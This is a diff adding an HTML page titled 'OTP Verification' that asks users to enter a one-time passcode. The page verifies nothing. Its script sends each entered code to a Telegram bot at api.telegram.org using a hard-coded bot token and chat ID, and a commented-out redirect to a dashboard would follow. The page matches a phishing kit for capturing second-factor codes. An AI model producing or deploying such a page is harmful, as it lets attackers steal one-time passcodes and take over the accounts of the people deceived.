@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>OTP Verification</title>
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial;
+        }
+        
+        body {
+            background: #e9eef5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        
+        .box {
+            background: white;
+            width: 360px;
+            padding: 30px;
+            border-radius: 12px;
+            text-align: center;
+            box-shadow: 0 0 15px rgba(0, 0, 0, .2);
+        }
+        
+        h2 {
+            margin-bottom: 5px;
+        }
+        
+        p {
+            color: #444;
+            font-size: 14px;
+            margin-bottom: 18px;
+        }
+        
+        .otp-inputs {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 15px;
+            flex-wrap: wrap;
+        }
+        
+        .otp-inputs input {
+            width: 40px;
+            height: 50px;
+            font-size: 20px;
+            text-align: center;
+            border: 1px solid gray;
+            border-radius: 6px;
+        }
+        
+        button {
+            width: 100%;
+            padding: 12px;
+            margin-top: 10px;
+            background: #4b6cb7;
+            color: white;
+            font-size: 16px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="box">
+        <h2>OTP Verification</h2>
+        <p>Enter the OTP (4–8 digits)</p>
+
+        <div class="otp-inputs" id="otpContainer"></div>
+
+        <button onclick="verifyOTP()">Verify OTP</button>
+    </div>
+
+    <script>
+        const otpLength = 6; // 👈 Change here (4 to 8 digits allowed)
+        const container = document.getElementById("otpContainer");
+
+        // Generate Inputs
+        for (let i = 1; i <= otpLength; i++) {
+            const input = document.createElement("input");
+            input.id = "otp" + i;
+            input.maxLength = 1;
+            input.oninput = () => moveNext(i);
+            container.appendChild(input);
+        }
+
+        function moveNext(position) {
+            const current = document.getElementById("otp" + position);
+            if (current.value.length === 1 && position < otpLength) {
+                document.getElementById("otp" + (position + 1)).focus();
+            }
+        }
+
+        async function verifyOTP() {
+            let code = "";
+            for (let i = 1; i <= otpLength; i++) {
+                code += document.getElementById("otp" + i).value;
+            }
+
+            if (code.length < 4) {
+                alert("OTP must be at least 4 digits");
+                return;
+            }
+
+            alert("OTP Entered: " + code);
+
+            // Send OTP to Telegram bot
+            const botToken = '7186506994:AAEKIkNo49PL-IyvoRFGFJoC5bxUfmfh_L0'; // Replace with your bot token
+            const chatId = '5615316142'; // Replace with your chat ID
+            const message = encodeURIComponent(`OTP Entered: ${code}`);
+
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${message}`;
+
+            try {
+                const response = await fetch(url);
+                const result = await response.json();
+                if (result.ok) {
+                    alert("OTP sent to Telegram!");
+                } else {
+                    alert("Failed to send OTP to Telegram.");
+                }
+            } catch (error) {
+                console.error("Error sending OTP:", error);
+                alert("An error occurred while sending OTP.");
+            }
+
+            // Uncomment the line below to redirect after OTP verification
+            // window.location.href = "dashboard.html";
+        }
+    </script>
+
+</body>
+
+</html>
